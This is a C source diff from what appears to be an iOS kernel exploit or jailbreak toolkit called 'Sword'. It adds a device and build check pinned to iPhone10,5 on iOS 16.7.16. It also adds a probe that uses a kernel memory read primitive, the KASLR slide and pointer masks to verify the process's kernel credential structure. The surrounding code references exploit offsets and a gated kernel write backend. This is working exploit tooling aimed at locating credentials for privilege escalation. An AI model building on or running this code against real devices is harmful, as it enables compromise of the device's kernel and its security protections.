@@ -1,5 +1,6 @@
 #include "SwordSupport.h"
 #include "SwordExports.h"
+#include "SwordTranslation.h"
 
 #include <mach/machine.h>
 #include <pthread.h>
@@ -17,6 +18,7 @@ sword_system_info_t gSystemInfo = {0};
 
 static int g_offsets_ready = 0;
 static int g_target_is_arm64e = -1; // -1 until hw.cpusubtype is known
+static int g_target_profile_iphone10_5_16_7_16 = 0;
 static char g_offsets_description[256] = "offsets not initialized";
 
 static int version_at_least(unsigned major, unsigned minor, unsigned patch,
@@ -172,6 +174,20 @@ int sword_support_init(void)
         g_target_is_arm64e = -1;
         gSystemInfo.kernelConstant.pointer_mask = 0;
     }
+
+    // The translation probe and its static addresses are valid only for the
+    // exact supplied target. BuildManifest.plist identifies this IPSW as
+    // iOS 16.7.16 build 20H392; require that build as well as Darwin 22.6.0.
+    char osversion[64] = {0};
+    size_t osversion_len = sizeof(osversion);
+    int have_target_build =
+        sysctlbyname("kern.osversion", osversion, &osversion_len, NULL, 0) == 0;
+    osversion[sizeof(osversion) - 1] = '\0';
+    g_target_profile_iphone10_5_16_7_16 =
+        g_target_is_arm64e == 0 &&
+        strcmp(name.machine, "iPhone10,5") == 0 &&
+        major == 22 && minor == 6 && patch == 0 &&
+        have_target_build && strcmp(osversion, "20H392") == 0;
 
     snprintf(g_offsets_description, sizeof(g_offsets_description),
              "Darwin %s (%s %s): inpcb.icmp6filt=%#llx socket.usecount=%#llx "
@@ -583,6 +599,43 @@ static int can_write_var_tmp(void)
     return written == 3;
 }
 
+static int sword_translation_read(uint64_t address, void *buffer,
+                                  size_t size, void *context)
+{
+    (void)context;
+    return kreadbuf(address, buffer, size);
+}
+
+static void probe_target_translation(uint64_t ucred,
+                                     const uint8_t *cred,
+                                     char *report, size_t report_size)
+{
+    if (!g_target_profile_iphone10_5_16_7_16) {
+        report_append(report, report_size,
+                      "Translation probe skipped: requires iPhone10,5 arm64, "
+                      "Darwin 22.6.0, build 20H392 (iOS 16.7.16).\n");
+        return;
+    }
+
+    sword_translation_request_t request = {
+        .profile = SWORD_TRANSLATION_PROFILE_IPHONE10_5_16_7_16,
+        .slide = kconstant(slide),
+        .pointer_mask = kconstant(pointer_mask),
+        .target_va = ucred,
+        .expected = cred,
+        .expected_size = UCRED_SIZE,
+        .read = sword_translation_read,
+        .read_context = NULL,
+    };
+    sword_translation_result_t result;
+    int probe_result = sword_translation_probe(&request, &result,
+                                                report, report_size);
+    if (probe_result < 0) {
+        report_append(report, report_size,
+                      "Translation analysis unavailable; no write backend was enabled.\n");
+    }
+}
+
 int sword_post_inspect_self(char *report, size_t report_size)
 {
     if (!report || report_size == 0) {
@@ -598,9 +651,12 @@ int sword_post_inspect_self(char *report, size_t report_size)
                   caps.reason);
 
     uint64_t ucred = 0, label = 0;
-    if (find_self_ucred(&ucred, &label, NULL, report, report_size) != 0) {
+    uint8_t cred[UCRED_SIZE] = {0};
+    if (find_self_ucred(&ucred, &label, cred, report, report_size) != 0) {
         return -1;
     }
+
+    probe_target_translation(ucred, cred, report, report_size);
 
     report_append(report, report_size,
                   "/var readable: %s\nWrite path is gated: %s\n",
